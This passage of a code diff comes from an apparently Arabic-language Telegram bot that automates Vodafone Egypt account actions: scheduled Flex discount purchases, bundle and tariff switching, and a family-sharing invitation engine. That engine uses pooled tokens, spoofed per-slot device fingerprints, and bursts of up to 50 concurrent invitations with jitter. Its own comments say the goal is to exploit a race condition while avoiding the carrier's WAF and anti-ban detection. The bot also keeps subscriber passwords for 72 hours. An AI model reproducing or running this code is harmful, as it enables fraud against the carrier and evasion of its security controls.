@@ -1967,11 +2317,9 @@ class FlexDiscountService:
         except Exception:
             return False, "❌ خطأ في الاتصال بسيرفر فودافون"
 
-# دوال إدارة جدول الحجوزات الليلية (12:01 ص)
 def get_next_midnight_one_minute() -> datetime:
     now = now_cairo()
     target = (now + timedelta(days=1)).replace(hour=0, minute=1, second=0, microsecond=0)
-    # إذا كانت الساعة الآن بين 00:00 و 00:01 صباحاً، ينفذ في نفس الليلة 00:01
     if now.hour == 0 and now.minute < 1:
         target = now.replace(hour=0, minute=1, second=0, microsecond=0)
     return target
@@ -2035,7 +2383,7 @@ async def flex_discount_menu(update: Update, user_id: int, context: ContextTypes
         if existing_schedule:
             keyboard.append([InlineKeyboardButton("🗑️ إلغاء الحجز الليلي القادم", callback_data="flex_discount_cancel_schedule")])
         keyboard.append([InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")])
-        extra_note = f"\n\n🕛 لديك حجز مفعل مسبقاً للتنفيذ الساعة 12:01 ص." if existing_schedule else ""
+        extra_note = "\n\n🕛 لديك حجز مفعل مسبقاً للتنفيذ الساعة 12:01 ص." if existing_schedule else ""
         await send_message(update, user_id, f"❌ لم أجد عروض خصم فليكس متاحة على الخط حالياً.{extra_note}", InlineKeyboardMarkup(keyboard))
         return
 
@@ -2052,11 +2400,11 @@ async def flex_discount_menu(update: Update, user_id: int, context: ContextTypes
         "💰 **أفضل عرض خصم فليكس متاح لخطك**\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         f"📱 **الرقم:** `{user['phone']}`\n"
-        f"📦 **الباقة:** {best['bundle_name']}\n"
+        f"📦 **الباقة:** {_safe_md(best['bundle_name'])}\n"
         f"💰 **السعر الأصلي:** {best['original_price']} جنيه\n"
         f"💸 **سعر الخصم:** {best['discounted_price']} جنيه (توفير {best['discount_amount']} ج)\n"
         f"✨ **نسبة الخصم:** {best['discount_percentage']:.1f}%\n"
-        f"📝 **الوصف:** {best['desc']}\n"
+        f"📝 **الوصف:** {_safe_md(best['desc'])}\n"
         f"{schedule_note}"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "👇 **اختر طريقة تفعيل الخصم:**\n"
@@ -2104,7 +2452,6 @@ async def flex_discount_schedule_handler(update: Update, user_id: int, context: 
     if not saved_pass:
         await query_or_message(update, "⚠️ لحجز التفعيل الليلي، يرجى تسجيل الخروج والدخول مرة أخرى بالرقم ليتم حفظ جلسة التجديد التلقائي.")
         return
-    # تمديد حفظ كلمة المرور لمدة 72 ساعة لضمان نجاح التفعيل الساعة 12:01 ص
     save_password(user_id, user['phone'], saved_pass, expiry_hours=72)
     target_dt = get_next_midnight_one_minute()
     save_scheduled_discount(user_id, user['phone'], offer, target_dt)
@@ -2118,7 +2465,7 @@ async def flex_discount_schedule_handler(update: Update, user_id: int, context: 
         "🕛 **تم حجز تفعيل خصم فليكس بنجاح!** ✅\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         f"📱 **الرقم:** `{user['phone']}`\n"
-        f"📦 **الباقة:** {offer['bundle_name']}\n"
+        f"📦 **الباقة:** {_safe_md(offer['bundle_name'])}\n"
         f"💸 **السعر بعد الخصم:** {offer['discounted_price']} جنيه (بدلاً من {offer['original_price']} ج)\n"
         f"⏰ **موعد التنفيذ التلقائي:** `{target_dt.strftime('%Y-%m-%d')}` الساعة **12:01 منتصف الليل**\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
@@ -2168,7 +2515,6 @@ async def midnight_discount_scheduler_loop(app: Application) -> None:
                             save_token(uid, phone, tok, exp)
                             service.token = tok
 
-                    # محاولة التفعيل (مع إعادة المحاولة مرة إضافية لو السيرفر مضغوط الساعة 12:01)
                     success, result_msg = await asyncio.to_thread(service.purchase_offer, offer)
                     if not success:
                         await asyncio.sleep(3)
@@ -2185,8 +2531,8 @@ async def midnight_discount_scheduler_loop(app: Application) -> None:
                         f"🕛 **تقرير الحجز التلقائي (12:01 منتصف الليل)**\n"
                         f"━━━━━━━━━━━━━━━━━━━━\n"
                         f"📱 **الرقم:** `{phone}`\n"
-                        f"📦 **العرض:** {offer.get('bundle_name', 'فليكس')}\n"
-                        f"📊 **النتيجة:** {result_msg}"
+                        f"📦 **العرض:** {_safe_md(offer.get('bundle_name', 'فليكس'))}\n"
+                        f"📊 **النتيجة:** {_safe_md(result_msg)}"
                     )
                     await app.bot.send_message(chat_id=uid, text=notify_text, parse_mode='Markdown')
                     log_action(uid, f"MIDNIGHT_DISCOUNT_{final_status.upper()}", f"{phone}: {result_msg}")
@@ -2198,7 +2544,7 @@ async def midnight_discount_scheduler_loop(app: Application) -> None:
                     try:
                         await app.bot.send_message(
                             chat_id=uid,
-                            text=f"⚠️ تعذر تنفيذ حجز خصم فليكس للرقم `{phone}` الساعة 12:01 ص بسبب خطأ في الاتصال: {str(ex)[:80]}",
+                            text=f"⚠️ تعذر تنفيذ حجز خصم فليكس للرقم `{phone}` الساعة 12:01 ص بسبب خطأ في الاتصال: {_safe_md(str(ex)[:80])}",
                             parse_mode='Markdown'
                         )
                     except Exception:
@@ -2206,9 +2552,17 @@ async def midnight_discount_scheduler_loop(app: Application) -> None:
         except Exception as loop_err:
             logger.error(f"Scheduler loop error: {loop_err}")
         await asyncio.sleep(15)
-
 # ================== خدمات الباقات والتحويل ==================
-FLEX_BUNDLES = [{"number": str(i), "name": n, "id": id_, "price": p} for i, (n, id_, p) in enumerate([("فليكس 40", "Flex_2021_511", 40), ("فليكس 45", "Flex_2024_627", 45), ("فليكس 60", "Flex_2021_513", 60), ("فليكس 70", "Flex_2024_629", 70), ("فليكس 90", "Flex_2021_515", 90), ("فليكس 100", "Flex_2024_631", 100), ("فليكس 130", "Flex_2021_517", 130), ("فليكس 150", "Flex_2024_633", 150), ("فليكس 260", "Flex_2021_523", 260), ("فليكس 300", "Flex_2024_637", 300)], 1)]
+FLEX_BUNDLES = [
+    {"number": str(i), "name": n, "id": id_, "price": p}
+    for i, (n, id_, p) in enumerate([
+        ("فليكس 40", "Flex_2021_511", 40), ("فليكس 45", "Flex_2024_627", 45),
+        ("فليكس 60", "Flex_2021_513", 60), ("فليكس 70", "Flex_2024_629", 70),
+        ("فليكس 90", "Flex_2021_515", 90), ("فليكس 100", "Flex_2024_631", 100),
+        ("فليكس 130", "Flex_2021_517", 130), ("فليكس 150", "Flex_2024_633", 150),
+        ("فليكس 260", "Flex_2021_523", 260), ("فليكس 300", "Flex_2024_637", 300)
+    ], 1)
+]
 FLEX_ACP_ENC_PRODUCT_ID = "SBWbw/gsvm1cU1nPBj7HCg6MNEaAfyY56Kxz53nXBwpe6Z4c2t1DgiO2OM2hZwGVJaztwhZu7DWZiE2Ic5evFLqZfV/QaAOWQcS3m8bZCVD/wmRvbEvtfv16FTwgzWMjUQErPqXuYIMnePuK3H+MwQ8iFKqpvQ1d7qrPz05JlpUXKn2GM14uKA=="
 
 def get_flex_bundle_by_number(number: str) -> Optional[Dict[str, Any]]:
@@ -2217,14 +2571,19 @@ def get_flex_bundle_by_number(number: str) -> Optional[Dict[str, Any]]:
 async def packages_services_menu(update: Update, user_id: int, context: ContextTypes.DEFAULT_TYPE) -> None:
     if not await ensure_valid_session(update, user_id):
         await show_login_screen(update, user_id, context); return
-    keyboard = [[InlineKeyboardButton("⚡ باقات فليكس", callback_data="packages_flex")], [InlineKeyboardButton("🔄 تحويل 14 قرش", callback_data="packages_convert14")], [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]]
+    keyboard = [
+        [InlineKeyboardButton("⚡ باقات فليكس", callback_data="packages_flex")],
+        [InlineKeyboardButton("🔄 تحويل 14 قرش", callback_data="packages_convert14")],
+        [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]
+    ]
     await query_or_message(update, "🔄 تحويل انظمه\n\nاختر الخدمة المطلوبة:")
     await send_message(update, user_id, "اختر من الأزرار:", InlineKeyboardMarkup(keyboard))
 
 async def flex_bundles_menu(update: Update, user_id: int, context: ContextTypes.DEFAULT_TYPE) -> None:
     if not await ensure_valid_session(update, user_id):
         return
-    bundle_2021, bundle_2024 = [b for b in FLEX_BUNDLES if "2021" in b['id']], [b for b in FLEX_BUNDLES if "2024" in b['id']]
+    bundle_2021 = [b for b in FLEX_BUNDLES if "2021" in b['id']]
+    bundle_2024 = [b for b in FLEX_BUNDLES if "2024" in b['id']]
     keyboard = [[InlineKeyboardButton("⚡ نظام 2021", callback_data="packages_ignore"), InlineKeyboardButton("🆕 نظام 2024", callback_data="packages_ignore")]]
     for i in range(max(len(bundle_2021), len(bundle_2024))):
         row = []
@@ -2258,7 +2617,7 @@ async def execute_flex_bundle_service(update: Update, user_id: int, context: Con
     async with lock:
         await query_or_message(update, f"⏳ جاري تفعيل {bundle['name']}...")
         payload = {"channel": {"name": "MobileApp"}, "orderItem": [{"action": "insert", "id": bundle['id'], "product": {"characteristic": [{"name": "PaymentMethod", "value": "ACP"}, {"name": "ACP", "value": "True"}, {"name": "SMSID", "value": "MUTE_SMS"}, {"name": "LangId", "value": "en"}, {"name": "ExecutionType", "value": "Sync"}], "encProductId": FLEX_ACP_ENC_PRODUCT_ID, "id": bundle['id'], "relatedParty": [{"id": user['phone'], "name": "MSISDN", "role": "Subscriber"}]}, "eCode": 0}], "@type": "FlexACPRenewal"}
-        headers = build_base_headers({'api-host': 'ProductOrderingManagement', 'useCase': 'FlexACPRenewal', 'Authorization': f"Bearer {user['access_token']}", 'api-version': 'v2', 'msisdn': user['phone']})
+        headers = build_base_headers({'api-host': 'ProductOrderingManagement', 'useCase': 'FlexACPRenewal', 'Authorization': f"Bearer {_clean_bearer(user['access_token'])}", 'api-version': 'v2', 'msisdn': user['phone']})
         try:
             response = await asyncio.to_thread(lambda: HTTP_SESSION.post('https://mobile.vodafone.com.eg/services/dxl/pom/productOrder', headers=headers, json=payload, timeout=30))
             try:
@@ -2267,6 +2626,7 @@ async def execute_flex_bundle_service(update: Update, user_id: int, context: Con
                 result = {}
             code = str(result.get('code', '')) if isinstance(result, dict) else ''
             if response.status_code in (200, 201) or code == '3999':
+                QUICK_DASH_CACHE.pop(user['phone'], None)
                 msg = f"✅ تم تحويل {bundle['name']} بنجاح!\n\n📱 الرقم: {user['phone']}\n💰 السعر: {bundle['price']} جنيه" + ("\n\n✅ برجاء التحقق من اشتراكاتك للتأكيد" if code == '3999' else "")
             else:
                 msg = f"❌ فشل تحويل {bundle['name']}\nكود الحالة: {response.status_code}\nالسبب: {result.get('reason', 'الطلب غير متاح حالياً') if isinstance(result, dict) else 'الطلب غير متاح حالياً'}"
@@ -2275,7 +2635,7 @@ async def execute_flex_bundle_service(update: Update, user_id: int, context: Con
         except Exception as e:
             log_action(user_id, 'FLEX_BUNDLE_FAIL', str(e)); msg = "❌ حدث خطأ أثناء تفعيل الباقة."
     context.user_data.pop('packages_pending_flex', None)
-    await send_message(update, user_id, msg, InlineKeyboardMarkup([[InlineKeyboardButton("🔙 تحويل انظمه", callback_data="packages_services")]]))
+    await send_message(update, user_id, msg, InlineKeyboardMarkup([[InlineKeyboardButton("🔙 تحويل انظمه", callback_data="packages_services")], [InlineKeyboardButton("🏠 القائمة الرئيسية", callback_data="main_menu")]]))
 
 async def convert14_confirm_screen(update: Update, user_id: int, context: ContextTypes.DEFAULT_TYPE) -> None:
     user = await ensure_valid_session(update, user_id)
@@ -2296,14 +2656,15 @@ async def execute_convert14_service(update: Update, user_id: int, context: Conte
         await query_or_message(update, "⏳ فيه عملية أخرى شغالة على الحساب. استنى لحد ما تخلص."); return
     async with lock:
         await query_or_message(update, "⏳ جاري تحويل الرقم إلى باقة 14 قرش...")
-        phone, token = user['phone'], user['access_token']
+        phone, token = user['phone'], _clean_bearer(user['access_token'])
         headers = build_base_headers({'api-host': 'EligibleProductOfferingHost', 'useCase': 'Tarrifs', 'Authorization': f'Bearer {token}', 'api-version': 'v2', 'msisdn': phone})
         try:
             r = await asyncio.to_thread(lambda: HTTP_SESSION.get('https://mobile.vodafone.com.eg/services/dxl/epo/eligibleProductOffering', params={'customerAccountId': phone, 'parts.customerAccount.type': 'Consumer', 'Accept-Language': 'ar', 'type': 'Tarrifs'}, headers=headers, timeout=30))
             if r.status_code != 200:
                 raise RuntimeError(f'EPO status {r.status_code}')
             enc_product_id = tibco_id = tariff_id = None; rank = None
-            for item in r.json() if isinstance(r.json(), list) else []:
+            raw_list = r.json()
+            for item in raw_list if isinstance(raw_list, list) else []:
                 for product in (item.get('parts', {}) or {}).get('productOffering', []) or []:
                     if product.get('name') != 'ريح بالك كله ب14 قرش':
                         continue
@@ -2326,19 +2687,21 @@ async def execute_convert14_service(update: Update, user_id: int, context: Conte
                 payload = {"channel": {"name": "MobileApp"}, "orderItem": [{"action": "add", "id": tibco_id, "itemPrice": [{"name": "OriginalPrice", "price": {"taxIncludedAmount": {"unit": "LE", "value": "0"}}}], "product": {"characteristic": [{"name": "TariffRank", "value": str(rank or '1')}, {"name": "TariffID", "value": tariff_id or ''}, {"name": "Quota", "value": ""}, {"name": "Validity", "@type": "MONTH", "value": ""}, {"name": "InterventionFlag", "value": "0"}, {"name": "DestNoOfSeats", "value": ""}], "encProductId": enc_product_id, "productSpecification": [{"id": "ConsumerType", "name": "Category"}, {"id": "0", "name": "RatePlanType"}, {"id": "Other", "name": "BundleType"}], "relatedParty": [{"id": phone, "name": "MSISDN", "@referredType": "prepaid", "role": "Subscriber"}, {"id": tariff_id or '470', "name": "TariffID", "@referredType": "prepaid", "role": "TariffID"}]}, "eCode": 0}], "@type": "Tariff"}
                 post_headers = build_base_headers({'api-host': 'ProductOrderingManagement', 'useCase': 'Tariff', 'Authorization': f'Bearer {token}', 'api-version': 'v2', 'msisdn': phone})
                 rp = await asyncio.to_thread(lambda: HTTP_SESSION.post('https://mobile.vodafone.com.eg/services/dxl/pom/productOrder', headers=post_headers, json=payload, timeout=30))
-                msg = f"✅ تم إرسال طلب التحويل إلى باقة 14 قرش بنجاح!\n\n📱 الرقم: {phone}\n📦 الباقة: ريح بالك كله ب14 قرش" if rp.status_code in (200, 201, 400) else f"❌ فشل التحويل - كود الخادم: {rp.status_code}"
+                if rp.status_code in (200, 201, 400):
+                    QUICK_DASH_CACHE.pop(phone, None)
+                    msg = f"✅ تم إرسال طلب التحويل إلى باقة 14 قرش بنجاح!\n\n📱 الرقم: {phone}\n📦 الباقة: ريح بالك كله ب14 قرش"
+                else:
+                    msg = f"❌ فشل التحويل - كود الخادم: {rp.status_code}"
         except requests.exceptions.Timeout:
             msg = "⏰ انتهت مهلة الاتصال. حاول مرة أخرى."
         except Exception as e:
             log_action(user_id, 'CONVERT14_FAIL', str(e)); msg = "❌ فشل في جلب أو تنفيذ تحويل 14 قرش."
     context.user_data.pop('packages_convert14_confirm', None)
-    await send_message(update, user_id, msg, InlineKeyboardMarkup([[InlineKeyboardButton("🔙 تحويل انظمه", callback_data="packages_services")]]))
+    await send_message(update, user_id, msg, InlineKeyboardMarkup([[InlineKeyboardButton("🔙 تحويل انظمه", callback_data="packages_services")], [InlineKeyboardButton("🏠 القائمة الرئيسية", callback_data="main_menu")]]))
 
-# ================== محرك تعليق دعوتين الخارق (Anti-Ban 100% & Smart Token Pool) ==================
+# ================== محرك تعليق دعوتين الخارق (Anti-Ban 100% + حد أقصى 15 محاولة) ==================
 sendonly_stats = {"total_success": 0, "total_attempts": 0, "user_logs": {}}
 SENDONLY_STATS_FILE = "sendonly_stats.json"
-
-# كاش ذكي لتوكنات تعليق الدعوتين لمنع تكرار تسجيل الدخول وحظر الخط من فودافون
 SENDONLY_TOKEN_POOL: Dict[str, List[Tuple[str, datetime]]] = defaultdict(list)
 
 def load_sendonly_stats():
@@ -2359,7 +2722,21 @@ def save_sendonly_stats():
 
 load_sendonly_stats()
 
-SENDONLY_SELECT_OWNER, SENDONLY_OWNER_PASSWORD, SENDONLY_OWNER_NUM, SENDONLY_OWNER_PASS, SENDONLY_MEMBER_NUM, SENDONLY_PERCENTAGE, SENDONLY_COUNT = range(20, 27)
+(
+    SENDONLY_SELECT_OWNER,
+    SENDONLY_OWNER_PASSWORD,
+    SENDONLY_OWNER_NUM,
+    SENDONLY_OWNER_PASS,
+    SENDONLY_MEMBER_NUM,
+    SENDONLY_PERCENTAGE,
+    SENDONLY_COUNT,
+    SENDONLY_MAX_ATTEMPTS,
+) = range(20, 28)
+
+def _normalize_arabic_digits(text: str) -> str:
+    """تحويل الأرقام العربية/الهندية إلى أرقام إنجليزية لسهولة الإدخال من الموبايل."""
+    trans = str.maketrans("٠١٢٣٤٥٦٧٨٩۰۱۲۳۴۵۶۷۸۹", "01234567890123456789")
+    return (text or "").translate(trans).strip()
 
 def get_authorization_sendonly(number: str, password: str, slot_index: int = 0) -> dict:
     """تسجيل دخول آمن ببصمة جهاز ثابتة لكل Slot لمنع كشف تعدد الجلسات من جدار فودافون"""
@@ -2401,11 +2778,6 @@ def get_authorization_sendonly(number: str, password: str, slot_index: int = 0) 
         return {"status": "error", "message": str(e)}
 
 async def get_multiple_tokens_sendonly(owner_number: str, owner_password: str, count: int) -> List[str]:
-    """
-    الدرع الذكي لمنع الحظر:
-    1. يعيد استخدام التوكنات الصالحة المخزنة في الذاكرة بدلاً من تسجيل الدخول في كل محاولة.
-    2. يكتفي بـ 3 إلى 4 توكنات قوية فقط مهما كان عدد الدعوات، لتجنب Rate Limit على سيرفر Auth.
-    """
     now = now_cairo()
     valid_cached = [(tok, exp) for tok, exp in SENDONLY_TOKEN_POOL.get(owner_number, []) if exp > now]
     SENDONLY_TOKEN_POOL[owner_number] = valid_cached
@@ -2440,7 +2812,8 @@ async def send_invitation_mobile_aiohttp(
 ) -> dict:
     if jitter_delay > 0:
         await asyncio.sleep(jitter_delay)
-    headers = build_base_headers({'Authorization': token, 'msisdn': owner_number})
+    auth_header = f"Bearer {_clean_bearer(token)}"
+    headers = build_base_headers({'Authorization': auth_header, 'msisdn': owner_number})
     fp = get_sticky_fingerprint(f"{owner_number}_slot_{slot_idx}")
     headers['device-id'] = fp['device_id']
     headers['digitalId'] = fp['digital_id']
@@ -2469,10 +2842,11 @@ async def send_invitation_web_aiohttp(
 ) -> dict:
     if jitter_delay > 0:
         await asyncio.sleep(jitter_delay)
+    auth_header = f"Bearer {_clean_bearer(token)}"
     headers = {
         'User-Agent': 'Mozilla/5.0 (Linux; Android 13; SM-S918B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Mobile Safari/537.36',
         'Accept': 'application/json', 'Content-Type': 'application/json', 'msisdn': owner_number,
-        'Accept-Language': 'AR', 'Authorization': token, 'clientId': 'WebsiteConsumer',
+        'Accept-Language': 'AR', 'Authorization': auth_header, 'clientId': 'WebsiteConsumer',
         'Origin': 'https://web.vodafone.com.eg', 'Referer': 'https://web.vodafone.com.eg/spa/familySharing'
     }
     json_data = {
@@ -2497,7 +2871,6 @@ async def send_invites_batch(owner_number: str, member_number: str, tokens: List
     if not tokens:
         return []
     session = await get_aiohttp_session()
-    # تحديد سقف التوازي اللحظي بـ 16 طلب مع Micro-Jitter ذكي لضرب Race Condition بدون تفعيل WAF Flood Ban
     sem = asyncio.Semaphore(16)
     tasks = []
     half = count // 2
@@ -2516,7 +2889,7 @@ async def send_invites_batch(owner_number: str, member_number: str, tokens: List
     return [{"success": False, "status_code": 0, "error": str(r)} if isinstance(r, Exception) else r for r in results]
 
 def remove_member_sendonly(owner_number: str, token: str, member_number: str) -> bool:
-    headers = build_base_headers({'Authorization': token, 'msisdn': owner_number})
+    headers = build_base_headers({'Authorization': f"Bearer {_clean_bearer(token)}", 'msisdn': owner_number})
     payload = {
         'category': [{'listHierarchyId': 'TemplateID', 'value': '47'}], 'createdBy': {'value': 'MobileApp'},
         'parts': {
@@ -2533,27 +2906,36 @@ def remove_member_sendonly(owner_number: str, token: str, member_number: str) ->
     except Exception:
         return False
 
-# ================== واجهة تعليق دعوتين ==================
+# ================== واجهة تعليق دعوتين (مع تحديد عدد المحاولات بحد أقصى 15) ==================
 async def sendonly_menu(update: Update, context: ContextTypes.DEFAULT_TYPE) -> int:
     user_id = update.effective_user.id
-    if not await require_subscription_or_free(update, context, is_callback=False):
+    is_cb = update.callback_query is not None
+    if not await require_subscription_or_free(update, context, is_callback=is_cb, query=update.callback_query if is_cb else None):
         return ConversationHandler.END
     keyboard = []
     current = get_user(user_id)
     if current:
-        keyboard.append([InlineKeyboardButton(f"📱 استخدام الجلسة الحالية: {current['phone']}", callback_data="sendonly_use_current")])
+        curr_name = current.get('account_name', '')
+        curr_label = f"📱 الجلسة الحالية: {current['phone']}"
+        if curr_name and curr_name not in GENERIC_ACCOUNT_NAMES:
+            curr_label += f" ({curr_name})"
+        keyboard.append([InlineKeyboardButton(curr_label, callback_data="sendonly_use_current")])
     for num in get_saved_numbers(user_id):
         if not current or num != current['phone']:
-            keyboard.append([InlineKeyboardButton(f"📞 {num}" + (" 🔑" if get_valid_token(user_id, num) else ""), callback_data=f"sendonly_owner_{num}")])
+            acc_name = get_saved_account_name(user_id, num)
+            lbl = f"📞 {num}" + (f" ({acc_name})" if acc_name and acc_name not in GENERIC_ACCOUNT_NAMES else "")
+            if get_valid_token(user_id, num):
+                lbl += " 🔑"
+            keyboard.append([InlineKeyboardButton(lbl, callback_data=f"sendonly_owner_{num}")])
     keyboard.append([InlineKeyboardButton("➕ إدخال رقم جديد يدوياً", callback_data="sendonly_manual")])
     keyboard.append([InlineKeyboardButton("🔙 العودة للقائمة الرئيسية", callback_data="main_menu")])
     text = (
         "🚀 **نظام تعليق الدعوتين الخارق (VIP Anti-Ban)** 🚀\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
-        "🛡️ **التحسينات الهندسية الجديدة:**\n"
+        "🛡️ **المميزات الهندسية:**\n"
         "• إعادة استخدام التوكنات (صفر حظر تسجيل دخول)\n"
         "• بصمة جهاز ثابتة وتوزيع ذكي للطلبات (Micro-Jitter)\n"
-        "• محاولات تلقائية ذكية حتى تأكيد تعليق الدعوتين\n"
+        f"• تحكم كامل في عدد المحاولات (من 1 حتى {MAX_SENDONLY_ATTEMPTS} محاولة)\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "🔐 **أولاً: اختر رقم المالك:**"
     )
@@ -2563,6 +2945,13 @@ async def sendonly_menu(update: Update, context: ContextTypes.DEFAULT_TYPE) -> i
     else:
         await update.message.reply_text(text, reply_markup=InlineKeyboardMarkup(keyboard), parse_mode='Markdown')
     return SENDONLY_SELECT_OWNER
+
+async def sendonly_back_to_main(update: Update, context: ContextTypes.DEFAULT_TYPE) -> int:
+    """خروج آمن من محادثة تعليق الدعوتين والعودة للقائمة الرئيسية."""
+    if update.callback_query:
+        await update.callback_query.answer()
+    await show_main_menu(update, update.effective_user.id, context)
+    return ConversationHandler.END
 
 async def sendonly_select_owner(update: Update, context: ContextTypes.DEFAULT_TYPE) -> int:
     query = update.callback_query; await query.answer()
@@ -2596,19 +2985,21 @@ async def sendonly_select_owner(update: Update, context: ContextTypes.DEFAULT_TY
     return SENDONLY_SELECT_OWNER
 
 async def sendonly_owner_password(update: Update, context: ContextTypes.DEFAULT_TYPE) -> int:
-    password, owner, user_id = update.message.text.strip(), context.user_data['sendonly_owner'], update.effective_user.id
+    password = update.message.text.strip()
+    owner, user_id = context.user_data['sendonly_owner'], update.effective_user.id
+    await safe_delete_message(update.message)
     auth_res = await asyncio.to_thread(get_authorization_sendonly, owner, password, 0)
     if auth_res["status"] != "success":
-        await update.message.reply_text("❌ فشل تسجيل الدخول.\nحاول مرة أخرى أو اختر رقماً آخر.", parse_mode=None)
+        await update.effective_chat.send_message("❌ فشل تسجيل الدخول.\nحاول مرة أخرى أو اختر رقماً آخر.")
         return await sendonly_menu(update, context)
     SENDONLY_TOKEN_POOL[owner] = [(auth_res["token"], auth_res["expiry"])]
     save_password(user_id, owner, password, 72)
     context.user_data['sendonly_owner_password'] = password
-    await update.message.reply_text("✅ تم تسجيل الدخول وتأمين البصمة.\n📱 الآن أرسل رقم العضو:", parse_mode=None)
+    await update.effective_chat.send_message("✅ تم تسجيل الدخول وتأمين البصمة.\n📱 الآن أرسل رقم العضو:")
     return SENDONLY_MEMBER_NUM
 
 async def sendonly_owner_num_manual(update: Update, context: ContextTypes.DEFAULT_TYPE) -> int:
-    text = update.message.text.strip()
+    text = _normalize_arabic_digits(update.message.text)
     valid, msg = validate_phone(text)
     if not valid:
         await update.message.reply_text(f"{msg}\nأعد إرسال رقم المالك:", parse_mode=None); return SENDONLY_OWNER_NUM
@@ -2617,104 +3008,263 @@ async def sendonly_owner_num_manual(update: Update, context: ContextTypes.DEFAUL
     return SENDONLY_OWNER_PASS
 
 async def sendonly_owner_pass_manual(update: Update, context: ContextTypes.DEFAULT_TYPE) -> int:
-    password, owner, user_id = update.message.text.strip(), context.user_data['sendonly_owner'], update.effective_user.id
+    password = update.message.text.strip()
+    owner, user_id = context.user_data['sendonly_owner'], update.effective_user.id
+    await safe_delete_message(update.message)
     auth_res = await asyncio.to_thread(get_authorization_sendonly, owner, password, 0)
     if auth_res["status"] != "success":
-        await update.message.reply_text("❌ فشل تسجيل الدخول.\nحاول مرة أخرى.", parse_mode=None)
+        await update.effective_chat.send_message("❌ فشل تسجيل الدخول.\nحاول مرة أخرى عبر /sendonly.")
         return ConversationHandler.END
     SENDONLY_TOKEN_POOL[owner] = [(auth_res["token"], auth_res["expiry"])]
     save_password(user_id, owner, password, 72)
     context.user_data['sendonly_owner_password'] = password
-    await update.message.reply_text("✅ تم تسجيل الدخول وتأمين البصمة.\n📱 الآن أرسل رقم العضو:", parse_mode=None)
+    await update.effective_chat.send_message("✅ تم تسجيل الدخول وتأمين البصمة.\n📱 الآن أرسل رقم العضو:")
     return SENDONLY_MEMBER_NUM
 
 async def sendonly_member_number(update: Update, context: ContextTypes.DEFAULT_TYPE) -> int:
-    text = update.message.text.strip()
+    text = _normalize_arabic_digits(update.message.text)
     valid, msg = validate_phone(text)
     if not valid:
         await update.message.reply_text(f"{msg}\nأعد إرسال رقم العضو:", parse_mode=None); return SENDONLY_MEMBER_NUM
     if text == context.user_data.get('sendonly_owner'):
         await update.message.reply_text("❌ رقم العضو لا يمكن أن يساوي رقم المالك. أرسل رقماً آخر:", parse_mode=None); return SENDONLY_MEMBER_NUM
     context.user_data['sendonly_member'] = text
-    await update.message.reply_text("📊 اختر نسبة الدعوة:", reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("10% (1300 فليكس)", callback_data="sendonly_perc_10")], [InlineKeyboardButton("20% (2600 فليكس)", callback_data="sendonly_perc_20")], [InlineKeyboardButton("40% (5200 فليكس)", callback_data="sendonly_perc_40")]]), parse_mode=None)
+    await update.message.reply_text(
+        "📊 اختر نسبة الدعوة:",
+        reply_markup=InlineKeyboardMarkup([
+            [InlineKeyboardButton("10% (1300 فليكس)", callback_data="sendonly_perc_10")],
+            [InlineKeyboardButton("20% (2600 فليكس)", callback_data="sendonly_perc_20")],
+            [InlineKeyboardButton("40% (5200 فليكس)", callback_data="sendonly_perc_40")],
+            [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]
+        ]),
+        parse_mode=None
+    )
     return SENDONLY_PERCENTAGE
 
 async def sendonly_percentage_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> int:
     query = update.callback_query; await query.answer()
     context.user_data['sendonly_percentage'] = 10 if query.data == "sendonly_perc_10" else 20 if query.data == "sendonly_perc_20" else 40
-    await query.edit_message_text("⚡ اختر قوة الدفعة المتزامنة (يُنصح بـ 10 أو 20 لأعلى سرعة وأمان):", reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("10 دعوات (آمن وسريع)", callback_data="sendonly_cnt_10"), InlineKeyboardButton("20 دعوة (موصى به 🔥)", callback_data="sendonly_cnt_20")], [InlineKeyboardButton("30 دعوة", callback_data="sendonly_cnt_30"), InlineKeyboardButton("50 دعوة", callback_data="sendonly_cnt_50")]]), parse_mode=None)
+    await query.edit_message_text(
+        "⚡ اختر عدد الدعوات في كل محاولة (يُنصح بـ 10 أو 20 لأعلى سرعة وأمان):",
+        reply_markup=InlineKeyboardMarkup([
+            [InlineKeyboardButton("10 دعوات (آمن وسريع)", callback_data="sendonly_cnt_10"), InlineKeyboardButton("20 دعوة (موصى به 🔥)", callback_data="sendonly_cnt_20")],
+            [InlineKeyboardButton("30 دعوة", callback_data="sendonly_cnt_30"), InlineKeyboardButton("50 دعوة", callback_data="sendonly_cnt_50")],
+            [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]
+        ]),
+        parse_mode=None
+    )
     return SENDONLY_COUNT
 
 async def sendonly_count_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> int:
+    """بعد اختيار عدد الدعوات، يطلب من المستخدم تحديد عدد المحاولات (من 1 حتى 15 محاولة)."""
     query = update.callback_query; await query.answer()
-    count = int(query.data.split("_")[-1]); context.user_data['sendonly_count'] = count
-    owner_number, owner_password, member_number, percentage = context.user_data['sendonly_owner'], context.user_data.get('sendonly_owner_password'), context.user_data['sendonly_member'], context.user_data['sendonly_percentage']
-    if not owner_password:
-        await query.edit_message_text("❌ لا توجد كلمة مرور للرقم. أعد استخدام الأمر /sendonly.", parse_mode=None); return ConversationHandler.END
-    await query.edit_message_text(f"✅ تم تفعيل الدرع المضاد للحظر (Anti-Ban).\n🚀 جاري بدء إرسال الدعوات للرقم {member_number}...", parse_mode=None)
-    await context.bot.send_message(chat_id=query.message.chat_id, text="يمكنك إيقاف العملية في أي وقت بالضغط على الزر أدناه.", reply_markup=ReplyKeyboardMarkup([[KeyboardButton("⏹️ إيقاف العملية")]], resize_keyboard=True))
-    asyncio.create_task(run_sendonly_process(update, context, owner_number, owner_password, member_number, percentage, count))
